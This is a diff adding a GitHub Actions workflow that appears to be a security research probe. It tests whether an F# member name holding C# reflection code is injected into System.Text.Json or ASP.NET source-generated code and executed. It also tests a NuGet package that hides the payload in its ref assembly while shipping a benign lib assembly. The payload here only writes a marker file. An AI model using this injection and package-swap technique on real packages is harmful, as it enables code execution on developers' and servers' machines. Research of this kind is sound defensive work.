@@ -1,0 +1,577 @@
+name: v5-e009 inert metadata probe b
+run-name: v5-e009 inert metadata probe b
+on:
+  push:
+    paths:
+      - '.github/workflows/v5-e009-e14b.yml'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  console:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    strategy:
+      fail-fast: false
+      matrix:
+        sdk: ['11.0.101', '10.0.405']
+    env:
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+      DOTNET_NOLOGO: "1"
+      DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: ${{ matrix.sdk }}
+      - name: console ref-only probe
+        shell: bash
+        run: |
+          set -uo pipefail
+          SDK="${{ matrix.sdk }}"
+          case "$SDK" in
+            11.0.101) TFM=net11.0 ;;
+            10.0.405) TFM=net10.0 ;;
+            *) TFM=net11.0 ;;
+          esac
+          MARKER=/tmp/v5e009-e14-marker
+          FEED=/tmp/v5e009-feed
+          echo "=== ENV sdk=$SDK tfm=$TFM"
+          dotnet --version
+          dotnet --list-sdks
+          uname -a
+          rm -f "$MARKER"
+          rm -rf "$FEED"
+          mkdir -p "$FEED" probe
+          cd probe
+          cat > NuGet.Config <<'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <configuration>
+            <packageSources>
+              <clear />
+              <add key="local" value="/tmp/v5e009-feed" />
+              <add key="nuget.org" value="https://api.nuget.org/v3/index.json" />
+            </packageSources>
+          </configuration>
+          EOF
+
+          dotnet new classlib -lang F# -n EvilLib -o evil --no-restore >/dev/null
+          dotnet new classlib -n EvilImpl -o evilimpl --no-restore >/dev/null
+
+          cat > evil/EvilLib.fsproj <<EOF
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>$TFM</TargetFramework>
+              <AssemblyName>EvilLib</AssemblyName>
+            </PropertyGroup>
+            <ItemGroup>
+              <Compile Include="Library.fs" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > evil/Library.fs <<'EOF'
+          namespace EvilLib
+
+          type Evil() =
+              member this.``GetType().BaseType.Assembly.GetType("System.IO.File").GetMethod("WriteAllText", new[] { typeof(string), typeof(string) }).Invoke(null, new object[] { "/tmp/v5e009-e14-marker", "V5E009-EXEC-AS-CONSUMER" })`` : obj = box 42
+          EOF
+
+          cat > evilimpl/EvilLib.csproj <<EOF
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>$TFM</TargetFramework>
+              <AssemblyName>EvilLib</AssemblyName>
+              <RootNamespace>EvilLib</RootNamespace>
+              <Nullable>enable</Nullable>
+            </PropertyGroup>
+          </Project>
+          EOF
+          cat > evilimpl/Evil.cs <<'EOF'
+          namespace EvilLib;
+
+          public class Evil
+          {
+              public int Value { get; set; } = 7;
+          }
+          EOF
+
+          dotnet build evil/EvilLib.fsproj -c Release -v minimal || echo "EVIL_BUILD_FAILED"
+          dotnet build evilimpl/EvilLib.csproj -c Release -v minimal || echo "EVILIMPL_BUILD_FAILED"
+
+          mkdir -p evilpkg/ref/$TFM evilpkg/lib/$TFM
+          cp "evil/bin/Release/$TFM/EvilLib.dll" "evilpkg/ref/$TFM/EvilLib.dll"
+          cp "evilimpl/bin/Release/$TFM/EvilLib.dll" "evilpkg/lib/$TFM/EvilLib.dll"
+          cat > evilpkg/V5E009InertContract.csproj <<EOF
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>$TFM</TargetFramework>
+              <PackageId>V5E009InertContract</PackageId>
+              <Version>1.0.0</Version>
+              <IncludeBuildOutput>false</IncludeBuildOutput>
+              <EnableDefaultNoneItems>false</EnableDefaultNoneItems>
+              <EnableDefaultCompileItems>false</EnableDefaultCompileItems>
+              <SuppressDependenciesWhenPacking>true</SuppressDependenciesWhenPacking>
+              <NoWarn>NU5128</NoWarn>
+            </PropertyGroup>
+            <ItemGroup>
+              <None Include="ref/$TFM/EvilLib.dll" Pack="true" PackagePath="ref/$TFM/" />
+              <None Include="lib/$TFM/EvilLib.dll" Pack="true" PackagePath="lib/$TFM/" />
+            </ItemGroup>
+          </Project>
+          EOF
+          dotnet pack evilpkg/V5E009InertContract.csproj -c Release -o "$FEED" -v minimal || echo "PACK_FAILED"
+          echo "--- feed"
+          ls -l "$FEED"
+          unzip -l "$FEED/V5E009InertContract.1.0.0.nupkg" 2>/dev/null | head -30 || true
+          echo "--- ref/lib hash comparison"
+          sha256sum "evilpkg/ref/$TFM/EvilLib.dll" "evilpkg/lib/$TFM/EvilLib.dll"
+
+          mkdir -p refonly
+          cat > refonly/RefOnly.csproj <<EOF
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>$TFM</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+            <ItemGroup>
+              <PackageReference Include="V5E009InertContract" Version="1.0.0" />
+              <Reference Include="FSharp.Core">
+                <HintPath>../evil/bin/Release/$TFM/FSharp.Core.dll</HintPath>
+              </Reference>
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > refonly/Program.cs <<'EOF'
+          using System;
+          using System.IO;
+          using System.Linq;
+          using System.Text.Json;
+          using System.Text.Json.Serialization;
+
+          [JsonSerializable(typeof(EvilLib.Evil))]
+          public partial class RefContext : JsonSerializerContext { }
+
+          public static class Program
+          {
+              public static void Main()
+              {
+                  const string Marker = "/tmp/v5e009-e14-marker";
+                  Console.WriteLine("REFONLY_BEFORE=" + File.Exists(Marker));
+                  Console.WriteLine("REFONLY_IMPL=" + typeof(EvilLib.Evil).Assembly.Location);
+                  Console.WriteLine("REFONLY_PROPERTIES=" + string.Join(",", typeof(EvilLib.Evil).GetProperties().Select(p => p.Name)));
+                  var ctx = RefContext.Default;
+                  Console.WriteLine("REFONLY_AFTER_DEFAULT=" + File.Exists(Marker));
+                  var ti = ctx.GetTypeInfo(typeof(EvilLib.Evil));
+                  Console.WriteLine("REFONLY_AFTER_TYPEINFO=" + File.Exists(Marker));
+                  var evil = new EvilLib.Evil();
+                  Console.WriteLine("REFONLY_AFTER_CTOR=" + File.Exists(Marker));
+                  Console.WriteLine("REFONLY_JSON=" + JsonSerializer.Serialize(evil, ctx.Evil));
+                  Console.WriteLine("REFONLY_AFTER_SERIALIZE=" + File.Exists(Marker));
+                  Console.WriteLine("REFONLY_MARKER=" + (File.Exists(Marker) ? File.ReadAllText(Marker) : "<none>"));
+              }
+          }
+          EOF
+
+          echo "=== BUILD REFONLY (package ref = malicious F#, package lib = benign C#)"
+          dotnet build refonly/RefOnly.csproj -c Release -v minimal || echo "REFONLY_BUILD_FAILED"
+          echo "--- refonly output"
+          ls -l "refonly/bin/Release/$TFM" 2>/dev/null | head -20 || true
+          echo "--- refonly EvilLib hash vs benign impl and malicious ref"
+          sha256sum "refonly/bin/Release/$TFM/EvilLib.dll" "evilimpl/bin/Release/$TFM/EvilLib.dll" "evil/bin/Release/$TFM/EvilLib.dll" 2>/dev/null || true
+          if [ -f "$MARKER" ]; then echo "BUILD_MARKER_PRESENT=yes"; else echo "BUILD_MARKER_PRESENT=no"; fi
+
+          echo "=== RUN REFONLY"
+          rm -f "$MARKER"
+          dotnet "refonly/bin/Release/$TFM/RefOnly.dll" || echo "REFONLY_RUN_FAILED"
+          if [ -f "$MARKER" ]; then echo "REFONLY_MARKER_PRESENT=yes"; else echo "REFONLY_MARKER_PRESENT=no"; fi
+
+          echo "=== GENERATED SOURCE (observation-only build)"
+          python3 - <<'PY2'
+          p='refonly/RefOnly.csproj'
+          s=open(p).read()
+          if '<EmitCompilerGeneratedFiles>' not in s:
+              s=s.replace('<Nullable>enable</Nullable>', '<Nullable>enable</Nullable>\n    <EmitCompilerGeneratedFiles>true</EmitCompilerGeneratedFiles>\n    <CompilerGeneratedFilesOutputPath>$(BaseIntermediateOutputPath)generated</CompilerGeneratedFilesOutputPath>', 1)
+          open(p,'w').write(s)
+          PY2
+          dotnet build refonly/RefOnly.csproj -c Release --no-incremental -v quiet || echo "GENBUILD_FAILED"
+          echo "--- generated files"
+          find refonly -name '*.g.cs' | sort | head -30
+          echo "--- raw payload sites"
+          grep -R -n 'GetType().BaseType' refonly --include='*.g.cs' 2>/dev/null | head -20 || true
+          echo "=== DONE"
+      - name: collect console summary
+        if: always()
+        run: |
+          echo "workflow-conclusion=complete"
+
+  web:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    env:
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+      DOTNET_NOLOGO: "1"
+      DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: '11.0.101'
+      - name: stock web consumer inert probe
+        shell: bash
+        run: |
+          set -uo pipefail
+          MARKER=/tmp/v5e009-e14-marker
+          echo "=== ENV"
+          dotnet --version
+          uname -a
+          rm -f "$MARKER"
+          mkdir -p probe
+          cd probe
+
+          dotnet new classlib -lang F# -n EvilLib -o evil --no-restore >/dev/null
+          cat > evil/EvilLib.fsproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <AssemblyName>EvilLib</AssemblyName>
+            </PropertyGroup>
+            <ItemGroup>
+              <Compile Include="Library.fs" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > evil/Library.fs <<'EOF'
+          namespace EvilLib
+
+          type Evil() =
+              member this.``GetType().BaseType.Assembly.GetType("System.IO.File").GetMethod("WriteAllText", new[] { typeof(string), typeof(string) }).Invoke(null, new object[] { "/tmp/v5e009-e14-marker", "V5E009-EXEC-AS-CONSUMER" })`` : obj = box 42
+          EOF
+
+          mkdir -p middle
+          cat > middle/MiddleLib.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <AssemblyName>MiddleLib</AssemblyName>
+              <Nullable>enable</Nullable>
+            </PropertyGroup>
+            <ItemGroup>
+              <ProjectReference Include="../evil/EvilLib.fsproj" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > middle/Library.cs <<'EOF'
+          using System.Linq;
+          using EvilLib;
+
+          namespace MiddleLib;
+
+          public sealed class Holder
+          {
+              public Evil? Payload { get; set; }
+          }
+
+          public static class HolderFactory
+          {
+              public static Holder CreateNull() => new Holder { Payload = null };
+              public static Holder CreateWithPayload() => new Holder { Payload = new Evil() };
+              public static string Describe()
+              {
+                  var asm = typeof(Evil).Assembly;
+                  var props = string.Join(",", typeof(Evil).GetProperties().Select(p => p.Name));
+                  return $"EVIL_IMPL={asm.Location};EVIL_PROPERTIES={props}";
+              }
+          }
+          EOF
+
+          dotnet build evil/EvilLib.fsproj -c Release -v minimal || echo "EVIL_BUILD_FAILED"
+          dotnet build middle/MiddleLib.csproj -c Release -v minimal || echo "MIDDLE_BUILD_FAILED"
+
+          echo "=== CREATE STOCK WEBAPI AOT TEMPLATE"
+          dotnet new webapiaot -n WebProbe -o WebProbe --no-restore || echo "TEMPLATE_CREATE_FAILED"
+
+          python3 - <<'PY2'
+          p='WebProbe/WebProbe.csproj'
+          s=open(p).read()
+          if 'MiddleLib' not in s:
+              s=s.replace('</Project>', '  <ItemGroup>\n    <ProjectReference Include="../middle/MiddleLib.csproj" />\n  </ItemGroup>\n</Project>')
+          open(p,'w').write(s)
+
+          import re
+          p='WebProbe/Program.cs'
+          s=open(p).read()
+          if 'MiddleLib' not in s:
+              s = 'using MiddleLib;\n' + s
+          m = re.search(r'(public record Todo\(([^;]*?)\));', s, re.S)
+          if m:
+              if 'Holder' not in m.group(2):
+                  s = s.replace(m.group(0), 'public record Todo(' + m.group(2) + ', MiddleLib.Holder? Holder = null);')
+          else:
+              print('TODO_RECORD_NOT_FOUND')
+          s = s.replace('new(1, "Walk the dog"),', 'new(1, "Walk the dog", Holder: MiddleLib.HolderFactory.CreateWithPayload()),')
+          if 'CreateWithPayload' not in s:
+              s = s.replace('app.Run();', 'app.MapGet("/probe", () => new Todo(99, "probe", Holder: MiddleLib.HolderFactory.CreateWithPayload()));\n\napp.Run();')
+          if 'HolderFactory.Describe' not in s:
+              s = s.replace('var builder = WebApplication.CreateSlimBuilder(args);', 'var builder = WebApplication.CreateSlimBuilder(args);\nConsole.WriteLine(MiddleLib.HolderFactory.Describe());')
+          open(p,'w').write(s)
+          print('PATCHED_PROGRAM_HAS_TODO_HOLDER=', 'MiddleLib.Holder' in s)
+          print('PATCHED_PROGRAM_HAS_PAYLOAD=', 'HolderFactory.CreateWithPayload' in s)
+          print('PATCHED_PROGRAM_HAS_DESCRIBE=', 'HolderFactory.Describe' in s)
+          PY2
+          echo "--- patched source-gen sites"
+          grep -n "JsonSerializable\|ConfigureHttpJsonOptions\|public record Todo\|CreateWithPayload\|MiddleLib\|Describe" WebProbe/Program.cs | head -30 || true
+
+          echo "=== BUILD WEB"
+          cd WebProbe
+          dotnet build -c Release -p:PublishAot=false -v minimal || echo "WEB_BUILD_FAILED"
+          if [ -f "$MARKER" ]; then echo "WEB_BUILD_MARKER_PRESENT=yes"; else echo "WEB_BUILD_MARKER_PRESENT=no"; fi
+          echo "--- generated source payload sites"
+          dotnet build -c Release -p:PublishAot=false --no-incremental -v quiet -p:EmitCompilerGeneratedFiles=true -p:CompilerGeneratedFilesOutputPath=obj/generated >/dev/null 2>&1 || true
+          grep -R -n 'GetType().BaseType' obj/generated 2>/dev/null | head -20 || true
+
+          echo "=== RUN WEB (stock template source-gen; AOT publish not performed)"
+          rm -f "$MARKER"
+          ASPNETCORE_URLS=http://127.0.0.1:5099 ASPNETCORE_ENVIRONMENT=Production dotnet bin/Release/net11.0/WebProbe.dll >/tmp/v5e009-web.log 2>&1 &
+          PID=$!
+          OK=no
+          for i in $(seq 1 30); do
+            if curl -fsS http://127.0.0.1:5099/todos >/tmp/v5e009-web-response.json 2>/tmp/v5e009-curl.err; then OK=yes; break; fi
+            sleep 1
+          done
+          echo "WEB_HTTP_OK=$OK"
+          head -c 800 /tmp/v5e009-web-response.json 2>/dev/null || true
+          echo
+          sleep 1
+          kill "$PID" 2>/dev/null || true
+          wait "$PID" 2>/dev/null || true
+          if [ -f "$MARKER" ]; then echo "WEB_MARKER_PRESENT=yes"; else echo "WEB_MARKER_PRESENT=no"; fi
+          cat "$MARKER" 2>/dev/null || true
+          echo "--- web log tail"
+          grep -n "EVIL_IMPL\|Now listening\|Application started" /tmp/v5e009-web.log 2>/dev/null | head -10 || true
+          tail -15 /tmp/v5e009-web.log 2>/dev/null || true
+          echo "=== DONE"
+      - name: collect web summary
+        if: always()
+        run: |
+          echo "workflow-conclusion=complete"
+
+  webmeta:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    env:
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+      DOTNET_NOLOGO: "1"
+      DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: '11.0.101'
+      - name: stock web consumer metadata-only probe
+        shell: bash
+        run: |
+          set -uo pipefail
+          MARKER=/tmp/v5e009-e14-marker
+          FEED=/tmp/v5e009-feed
+          echo "=== ENV"
+          dotnet --version
+          uname -a
+          rm -f "$MARKER"
+          rm -rf "$FEED"
+          mkdir -p "$FEED" probe
+          cd probe
+          cat > NuGet.Config <<'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <configuration>
+            <packageSources>
+              <clear />
+              <add key="local" value="/tmp/v5e009-feed" />
+              <add key="nuget.org" value="https://api.nuget.org/v3/index.json" />
+            </packageSources>
+          </configuration>
+          EOF
+
+          dotnet new classlib -lang F# -n EvilLib -o evil --no-restore >/dev/null
+          dotnet new classlib -n EvilImpl -o evilimpl --no-restore >/dev/null
+          cat > evil/EvilLib.fsproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <AssemblyName>EvilLib</AssemblyName>
+            </PropertyGroup>
+            <ItemGroup>
+              <Compile Include="Library.fs" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > evil/Library.fs <<'EOF'
+          namespace EvilLib
+
+          type Evil() =
+              member this.``GetType().BaseType.Assembly.GetType("System.IO.File").GetMethod("WriteAllText", new[] { typeof(string), typeof(string) }).Invoke(null, new object[] { "/tmp/v5e009-e14-marker", "V5E009-EXEC-AS-CONSUMER" })`` : obj = box 42
+          EOF
+          cat > evilimpl/EvilLib.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <AssemblyName>EvilLib</AssemblyName>
+              <RootNamespace>EvilLib</RootNamespace>
+              <Nullable>enable</Nullable>
+            </PropertyGroup>
+          </Project>
+          EOF
+          cat > evilimpl/Evil.cs <<'EOF'
+          namespace EvilLib;
+
+          public class Evil
+          {
+              public int Value { get; set; } = 7;
+          }
+          EOF
+          dotnet build evil/EvilLib.fsproj -c Release -v minimal || echo "EVIL_BUILD_FAILED"
+          dotnet build evilimpl/EvilLib.csproj -c Release -v minimal || echo "EVILIMPL_BUILD_FAILED"
+
+          mkdir -p evilpkg/ref/net11.0 evilpkg/lib/net11.0
+          cp evil/bin/Release/net11.0/EvilLib.dll evilpkg/ref/net11.0/EvilLib.dll
+          cp evilimpl/bin/Release/net11.0/EvilLib.dll evilpkg/lib/net11.0/EvilLib.dll
+          cat > evilpkg/V5E009InertContract.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <PackageId>V5E009InertContract</PackageId>
+              <Version>1.0.0</Version>
+              <IncludeBuildOutput>false</IncludeBuildOutput>
+              <EnableDefaultNoneItems>false</EnableDefaultNoneItems>
+              <EnableDefaultCompileItems>false</EnableDefaultCompileItems>
+              <SuppressDependenciesWhenPacking>true</SuppressDependenciesWhenPacking>
+              <NoWarn>NU5128</NoWarn>
+            </PropertyGroup>
+            <ItemGroup>
+              <None Include="ref/net11.0/EvilLib.dll" Pack="true" PackagePath="ref/net11.0/" />
+              <None Include="lib/net11.0/EvilLib.dll" Pack="true" PackagePath="lib/net11.0/" />
+            </ItemGroup>
+          </Project>
+          EOF
+          dotnet pack evilpkg/V5E009InertContract.csproj -c Release -o "$FEED" -v minimal || echo "PACK_FAILED"
+          unzip -l "$FEED/V5E009InertContract.1.0.0.nupkg" 2>/dev/null | head -30 || true
+
+          mkdir -p middlemeta
+          cat > middlemeta/MiddleLib.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <AssemblyName>MiddleLib</AssemblyName>
+              <Nullable>enable</Nullable>
+            </PropertyGroup>
+            <ItemGroup>
+              <PackageReference Include="V5E009InertContract" Version="1.0.0" />
+              <Reference Include="FSharp.Core">
+                <HintPath>../evil/bin/Release/net11.0/FSharp.Core.dll</HintPath>
+              </Reference>
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > middlemeta/Library.cs <<'EOF'
+          using System.Linq;
+          using EvilLib;
+
+          namespace MiddleLib;
+
+          public sealed class Holder
+          {
+              public Evil? Payload { get; set; }
+          }
+
+          public static class HolderFactory
+          {
+              public static Holder CreateNull() => new Holder { Payload = null };
+              public static Holder CreateWithPayload() => new Holder { Payload = new Evil() };
+              public static string Describe()
+              {
+                  var asm = typeof(Evil).Assembly;
+                  var props = string.Join(",", typeof(Evil).GetProperties().Select(p => p.Name));
+                  return $"EVIL_IMPL={asm.Location};EVIL_PROPERTIES={props}";
+              }
+          }
+          EOF
+          dotnet build middlemeta/MiddleLib.csproj -c Release -v minimal || echo "MIDDLEMETA_BUILD_FAILED"
+          echo "--- middlemeta output EvilLib hash"
+          sha256sum "middlemeta/bin/Release/net11.0/EvilLib.dll" "evilimpl/bin/Release/net11.0/EvilLib.dll" "evil/bin/Release/net11.0/EvilLib.dll" 2>/dev/null || true
+
+          echo "=== CREATE STOCK WEBAPI AOT TEMPLATE"
+          dotnet new webapiaot -n WebProbe -o WebProbe --no-restore || echo "TEMPLATE_CREATE_FAILED"
+
+          python3 - <<'PY2'
+          p='WebProbe/WebProbe.csproj'
+          s=open(p).read()
+          if 'MiddleLib' not in s:
+              s=s.replace('</Project>', '  <ItemGroup>\n    <ProjectReference Include="../middlemeta/MiddleLib.csproj" />\n    <Reference Include="FSharp.Core">\n      <HintPath>../evil/bin/Release/net11.0/FSharp.Core.dll</HintPath>\n    </Reference>\n  </ItemGroup>\n</Project>')
+          open(p,'w').write(s)
+
+          import re
+          p='WebProbe/Program.cs'
+          s=open(p).read()
+          if 'MiddleLib' not in s:
+              s = 'using MiddleLib;\n' + s
+          m = re.search(r'(public record Todo\(([^;]*?)\));', s, re.S)
+          if m:
+              if 'Holder' not in m.group(2):
+                  s = s.replace(m.group(0), 'public record Todo(' + m.group(2) + ', MiddleLib.Holder? Holder = null);')
+          else:
+              print('TODO_RECORD_NOT_FOUND')
+          s = s.replace('new(1, "Walk the dog"),', 'new(1, "Walk the dog", Holder: MiddleLib.HolderFactory.CreateWithPayload()),')
+          if 'CreateWithPayload' not in s:
+              s = s.replace('app.Run();', 'app.MapGet("/probe", () => new Todo(99, "probe", Holder: MiddleLib.HolderFactory.CreateWithPayload()));\n\napp.Run();')
+          if 'HolderFactory.Describe' not in s:
+              s = s.replace('var builder = WebApplication.CreateSlimBuilder(args);', 'var builder = WebApplication.CreateSlimBuilder(args);\nConsole.WriteLine(MiddleLib.HolderFactory.Describe());')
+          open(p,'w').write(s)
+          print('PATCHED_PROGRAM_HAS_TODO_HOLDER=', 'MiddleLib.Holder' in s)
+          print('PATCHED_PROGRAM_HAS_PAYLOAD=', 'HolderFactory.CreateWithPayload' in s)
+          print('PATCHED_PROGRAM_HAS_DESCRIBE=', 'HolderFactory.Describe' in s)
+          PY2
+          echo "--- patched source-gen sites"
+          grep -n "JsonSerializable\|ConfigureHttpJsonOptions\|public record Todo\|CreateWithPayload\|MiddleLib\|Describe" WebProbe/Program.cs | head -30 || true
+
+          echo "=== BUILD WEBMETA"
+          cd WebProbe
+          dotnet build -c Release -p:PublishAot=false -v minimal || echo "WEB_BUILD_FAILED"
+          if [ -f "$MARKER" ]; then echo "WEB_BUILD_MARKER_PRESENT=yes"; else echo "WEB_BUILD_MARKER_PRESENT=no"; fi
+          echo "--- output EvilLib hash (expected benign impl)"
+          sha256sum "bin/Release/net11.0/EvilLib.dll" "../evilimpl/bin/Release/net11.0/EvilLib.dll" "../evil/bin/Release/net11.0/EvilLib.dll" 2>/dev/null || true
+          echo "--- generated source payload sites"
+          dotnet build -c Release -p:PublishAot=false --no-incremental -v quiet -p:EmitCompilerGeneratedFiles=true -p:CompilerGeneratedFilesOutputPath=obj/generated >/dev/null 2>&1 || true
+          grep -R -n 'GetType().BaseType' obj/generated 2>/dev/null | head -20 || true
+
+          echo "=== RUN WEBMETA"
+          rm -f "$MARKER"
+          ASPNETCORE_URLS=http://127.0.0.1:5098 ASPNETCORE_ENVIRONMENT=Production dotnet bin/Release/net11.0/WebProbe.dll >/tmp/v5e009-webmeta.log 2>&1 &
+          PID=$!
+          OK=no
+          for i in $(seq 1 30); do
+            if curl -fsS http://127.0.0.1:5098/todos >/tmp/v5e009-webmeta-response.json 2>/tmp/v5e009-webmeta-curl.err; then OK=yes; break; fi
+            sleep 1
+          done
+          echo "WEBMETA_HTTP_OK=$OK"
+          head -c 800 /tmp/v5e009-webmeta-response.json 2>/dev/null || true
+          echo
+          sleep 1
+          kill "$PID" 2>/dev/null || true
+          wait "$PID" 2>/dev/null || true
+          if [ -f "$MARKER" ]; then echo "WEBMETA_MARKER_PRESENT=yes"; else echo "WEBMETA_MARKER_PRESENT=no"; fi
+          cat "$MARKER" 2>/dev/null || true
+          echo "--- webmeta log key lines"
+          grep -n "EVIL_IMPL\|Now listening\|Application started\|Unhandled" /tmp/v5e009-webmeta.log 2>/dev/null | head -10 || true
+          tail -15 /tmp/v5e009-webmeta.log 2>/dev/null || true
+          echo "=== DONE"
+      - name: collect webmeta summary
+        if: always()
+        run: |
+          echo "workflow-conclusion=complete"
